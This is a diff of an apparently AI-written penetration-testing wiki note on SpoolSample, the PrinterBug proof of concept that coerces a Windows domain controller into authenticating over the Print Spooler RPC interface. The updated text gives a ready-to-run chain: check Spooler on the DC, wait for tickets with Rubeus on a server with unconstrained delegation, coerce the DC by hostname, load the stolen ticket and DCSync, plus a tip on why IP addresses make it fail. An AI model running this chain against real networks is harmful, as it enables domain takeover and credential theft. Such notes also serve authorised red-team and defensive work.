@@ -2,20 +2,39 @@
 
 **Tags:** `#spoolsample` `#ntlmcoercion` `#msrprn` `#printerbug` `#unconstraineddelegation` `#activedirectory`
 
-Windows C# PoC (Lee Christensen) that coerces a target — most commonly a Domain Controller — into authenticating to an attacker-controlled host via MS-RPRN (the Print Spooler RPC interface). The original "PrinterBug" implementation; functionally the same technique as [[Tools/Lateral Movement/PrinterBug|printerbug.py]] but run on-host in C# instead of from Kali in Python. Classic use: coerce a DC with unconstrained delegation configured on a compromised server to steal its TGT.
+The original "PrinterBug" proof of concept (Lee Christensen, 2018): a Windows program that makes a remote host authenticate to a server you choose through MS-RPRN. It runs as the **current domain user**, so it's handy when you have a shell on a domain-joined host but no password. From Kali, use [[Tools/Lateral Movement/PrinterBug|printerbug.py]].
 
 **Source:** https://github.com/leechristensen/SpoolSample
-**Install:** build from source with Visual Studio/`msbuild`, or drop a prebuilt binary.
+**Install:** build `MS-RPRN.sln` with Visual Studio. The repo has no prebuilt release and hasn't changed since 2018.
+
+> [!note] **Checked 2026-12-22** by reading the tool's current source and running its help output. **Not run against a Windows target** (none here), so the attack results are from the source and Microsoft's documentation, not a lab.
+
+---
+
+## Stealing a DC's ticket through unconstrained delegation
+
+You need admin on a host with unconstrained delegation (`SRV01` here) and Spooler running on the DC.
 
 ```powershell
-# Coerce <dc_ip> to authenticate to <compromised_server> (which has unconstrained delegation)
-.\SpoolSample.exe <dc_ip> <compromised_server>
+# 0. Is Spooler running on the DC? A listing means yes; "path not found" means no
+dir \\dc01.domain.local\pipe\spoolss
+
+# 1. On SRV01, in an elevated shell: wait for tickets
+.\Rubeus.exe monitor /interval:5 /filteruser:DC01$ /nowrap
+
+# 2. In a second shell: coerce. Target first, capture host second, both as HOSTNAMES
+.\SpoolSample.exe dc01.domain.local srv01.domain.local
+
+# 3. Load the captured ticket, then DCSync
+.\Rubeus.exe ptt /ticket:<base64>
 ```
 
-> [!note] **See also** — [[Services/Active Directory/Kerberos|Kerberos]] Unconstrained Delegation section — this triggers the DC auth that gets captured with [[Tools/Lateral Movement/Rubeus|Rubeus]] `monitor`.
+> [!warning] **Use hostnames, not IPs.** Given an IP address, Windows falls back to NTLM, so no Kerberos ticket is sent and Rubeus shows nothing. This looks exactly like "the DC isn't vulnerable".
+
+> [!note] **See also** — [[Services/Active Directory/Kerberos|Kerberos]] (unconstrained delegation), [[Tools/Lateral Movement/Rubeus|Rubeus]] (`monitor`, `ptt`), [[Tools/Lateral Movement/PrinterBug|PrinterBug]] (the same attack from Kali), [[Tools/Lateral Movement/Coercer|Coercer]].
 
 ---
 
 *Created: 2026-07-27*
-*Updated: 2026-07-27*
-*Model: claude-sonnet-5*
+*Updated: 2026-12-22*
+*Model: claude-opus-5-6*
